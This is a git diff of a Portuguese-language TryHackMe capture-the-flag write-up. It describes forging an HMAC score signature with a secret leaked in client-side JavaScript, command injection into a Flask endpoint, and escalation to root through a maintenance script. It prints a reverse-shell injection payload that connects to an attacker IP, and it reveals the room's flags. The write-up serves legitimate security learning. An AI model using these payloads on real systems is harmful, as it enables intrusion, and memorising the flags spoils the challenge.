@@ -1,13 +1,15 @@
-# SQ1: The Unwinnable Game
+<img width="1279" height="994" alt="image" src="https://github.com/user-attachments/assets/b798eda9-34f3-40ba-b55d-39a204b0a2b8" /># SQ1: The Unwinnable Game
 
-> 🏴 **TryHackME CTF Writeup** — Exploração de uma aplicação web vulnerável a falsificação de assinatura HMAC (segredo exposto no client-side) e injeção de comando (Command Injection), seguida de escalação de privilégios via script de automação com permissões de root.
+>  **TryHackME CTF Writeup** — Exploração de uma aplicação web vulnerável a falsificação de assinatura HMAC (segredo exposto no client-side) e injeção de comando (Command Injection), seguida de escalação de privilégios via script de automação com permissões de root.
 > 
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image.png)
+<img width="1279" height="994" alt="image" src="https://github.com/user-attachments/assets/4c70621e-5dd1-4298-98c8-bd5b436beed0" />
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%201.png)
 
-## 📋 Sumário
+<img width="935" height="543" alt="image" src="https://github.com/user-attachments/assets/d28634f5-ac1b-441d-95da-0252d0584c9e" />
+
+
+##  Sumário
 
 - **Reconhecimento:** Nmap para descobrir o serviço web
 - **Fase 1:** Engenharia reversa do jogo e falsificação da assinatura HMAC-SHA256
@@ -18,21 +20,23 @@
 
 ---
 
-## 🔎 Reconhecimento
+##  Reconhecimento
 
 O IP alvo não abria nada no navegador na porta padrão, então rodei um **Nmap** para enumerar os serviços disponíveis.
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%202.png)
+<img width="1171" height="409" alt="image" src="https://github.com/user-attachments/assets/e88d47d5-f327-4ccc-a86d-c6065170a529" />
+
 
 O serviço web estava escondido na porta **31337**:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%203.png)
+<img width="870" height="765" alt="image" src="https://github.com/user-attachments/assets/14a17a97-90f2-4168-9102-f612b0e6d5cb" />
+
 
 Ao acessar, encontrei um mini-game: um "pega-toupeira" com o Yeti, onde é preciso clicar nele antes que desapareça. O tempo de reação diminui a cada rodada, tornando o jogo **matematicamente impossível** de vencer legitimamente — um sinal claro de que a vulnerabilidade estava na lógica de validação do servidor, não na habilidade do jogador.
 
 ---
 
-## 🎮 Fase 1 — Quebrando o jogo (falsificação de HMAC)
+##  Fase 1 — Quebrando o jogo (falsificação de HMAC)
 
 Analisando o JavaScript do jogo, o client calcula uma assinatura HMAC-SHA256 do placar final antes de enviá-lo ao servidor:
 
@@ -250,7 +254,8 @@ function hmacSha256Hex(keyStr, msgStr) {
 
 Usando o Burp Suite para interceptar o tráfego, confirmei que o client envia um `POST /api/score` com o placar e a assinatura:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%204.png)
+<img width="965" height="749" alt="image" src="https://github.com/user-attachments/assets/7b267285-28b0-4323-869c-a47debad8f1b" />
+
 
 A assinatura original era `b8623f8cdfc99d3cae8b46c38eda8a415ae6b9878996e91718970a66eaa2d39d` — a ideia agora era forjar uma nova assinatura para um `score` qualquer e virar `won: true`.
 
@@ -264,7 +269,8 @@ SCORE_SECRET = "yeti-loves-round-numbers"
 
 Usei o próprio código `hmacSha256Hex` direto no console do navegador, passando a chave e um score arbitrário (`100`, bem acima do necessário para vencer):
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%205.png)
+<img width="1274" height="916" alt="image" src="https://github.com/user-attachments/assets/5fd2c034-54ad-4205-898b-17918984d02e" />
+
 
 ```
 hmacSha256Hex("yeti-loves-round-numbers", "100")
@@ -273,19 +279,21 @@ hmacSha256Hex("yeti-loves-round-numbers", "100")
 
 Enviei o par `score=100` / `sig=ec84...` pelo Repeater do Burp Suite:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%206.png)
+<img width="1067" height="544" alt="image" src="https://github.com/user-attachments/assets/8185fa58-081d-4dbb-8873-5656edf7301d" />
 
-O servidor respondeu `won: true`. ✅
+
+O servidor respondeu `won: true`. 
 
 Para seguir a experiência pelo navegador (e ser redirecionado para `/vault` normalmente), ativei a interceptação no Burp e troquei o `score`/`sig` da requisição em tempo real, antes de ela seguir para o servidor:
 
 [Gravação de tela de 2026-12-28 20-05-45 (online-video-cutter.com)(1).mp4](SQ1%20The%20Unwinnable%20Game/Gravao_de_tela_de_2026-12-28_20-05-45_(online-video-cutter.com)(1).mp4)
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%207.png)
+<img width="1114" height="709" alt="image" src="https://github.com/user-attachments/assets/e6f2c7e1-87a6-43f6-ad09-f53adc7d195e" />
+
 
 ---
 
-## 🔓 Fase 2 — Command Injection no `/vault`
+##  Fase 2 — Command Injection no `/vault`
 
 Dentro do `/vault`, havia um formulário de "recuperação de cofre por household" (`household`), que enviava o valor para `/api/recover`:
 
@@ -305,7 +313,8 @@ document.getElementById("recover-form").addEventListener("submit", async (e) => 
 
 Testando o campo `household` com metacaracteres de shell, ficou evidente que o valor era injetado direto em um comando no servidor:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%208.png)
+<img width="1274" height="505" alt="image" src="https://github.com/user-attachments/assets/2aa18cfb-df04-4460-ac50-e2c23e8912c8" />
+
 
 Como a stack era Python/Flask, tentei obter um shell reverso diretamente pelo payload:
 
@@ -313,11 +322,12 @@ Como a stack era Python/Flask, tentei obter um shell reverso diretamente pelo pa
 ;python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect(("192.168.143.16",9001));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn("sh")'
 ```
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%209.png)
+<img width="538" height="426" alt="image" src="https://github.com/user-attachments/assets/20e6aafe-ea7f-4f11-80c3-82a9d20ffd02" />
+
 
 E recebi a conexão no listener local:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2010.png)
+
 
 ### Confirmando a causa raiz no código-fonte
 
@@ -400,7 +410,8 @@ O comentário do próprio código confirma: o parâmetro `household` é concaten
 
 Já no sistema, encontrei a primeira flag na home do usuário `relay`:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2011.png)
+<img width="449" height="223" alt="image" src="https://github.com/user-attachments/assets/ebd658a6-3ad8-4f22-b050-386af191672a" />
+
 
 ---
 
@@ -408,14 +419,17 @@ Já no sistema, encontrei a primeira flag na home do usuário `relay`:
 
 Olhando o histórico do bash do usuário `relay`, dois arquivos chamaram atenção: `flag_enun` e `keygen.py`.
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2012.png)
+<img width="667" height="736" alt="image" src="https://github.com/user-attachments/assets/2fdc7552-8070-4137-b093-60ac9a46a7a7" />
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2013.png)
+
+<img width="790" height="227" alt="image" src="https://github.com/user-attachments/assets/e2a8d5de-6ce9-4e4c-981f-7ff769311b36" />
+
 
 > 🚩 **Flag #2 encontrada**
 > 
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2014.png)
+<img width="908" height="234" alt="image" src="https://github.com/user-attachments/assets/f8e3828b-ad39-42d5-935c-a45ba942cfef" />
+
 
 ### Analisando o `keygen.py`
 
@@ -457,15 +471,17 @@ relay@tryhackme-2404:/opt/cypher-stream$ python3 keygen.py
 88986b5ea2e6d9c5
 ```
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2015.png)
+<img width="635" height="150" alt="image" src="https://github.com/user-attachments/assets/c443a55f-aa46-4f44-98de-429b55826c91" />
+
 
 Com a senha gerada, usei `su operator` para trocar de usuário e capturar a terceira flag:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2016.png)
+<img width="546" height="115" alt="image" src="https://github.com/user-attachments/assets/ea33f348-7762-4044-87ee-0d3018b9749c" />
+
 
 ---
 
-## 👑 Fase 4 — Escalação para `root`
+##  Fase 4 — Escalação para `root`
 
 Com o shell como `operator`, verifiquei usuários do sistema e binários SUID:
 
@@ -495,9 +511,11 @@ Ou seja: existe um processo rodando como **root** que varre a pasta `maintenance
 
 Antes disso, melhorei o shell usando o Metasploit (handler + `multi/handler`) para ganhar mais estabilidade e facilitar a próxima etapa:
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2017.png)
+<img width="860" height="596" alt="image" src="https://github.com/user-attachments/assets/5b3e99c9-db61-4da1-9139-7ca48b976b61" />
 
-![image.png](SQ1%20The%20Unwinnable%20Game/image%2018.png)
+
+<img width="925" height="825" alt="image" src="https://github.com/user-attachments/assets/6426a65e-e08a-4239-b604-c772d77a9e2b" />
+
 
 ### Script de exfiltração
 
@@ -539,12 +557,12 @@ Movi o script para `/home/operator/maintenance/`, e o processo de automação (r
 
 Nesse arquivo estava a flag final:
 
-> 🚩 **`THM{the_yeti_trusted_too_soon}`**
+>  **`THM{the_yeti_trusted_too_soon}`**
 > 
 
 ---
 
-## 🏁 Resumo das flags
+##  Resumo das flags
 
 | # | Flag | Contexto |
 | --- | --- | --- |
@@ -552,7 +570,7 @@ Nesse arquivo estava a flag final:
 | 2 | *(ver screenshot)* | Home do usuário `relay`, após análise do histórico bash |
 | 3 | `THM{the_yeti_trusted_too_soon}` | Root, via exfiltração usando a automação de `maintenance/` |
 
-## 💡 Lições aprendidas
+##  Lições aprendidas
 
 - **Nunca confie em validações feitas no client.** Um HMAC só prova posse da chave — se a chave vaza no bundle JS, qualquer um pode forjar assinaturas válidas.
 - **Nunca concatene input do usuário em comandos de shell.** `subprocess.check_output(cmd, shell=True)` com strings não sanitizadas é a receita clássica para Command Injection.
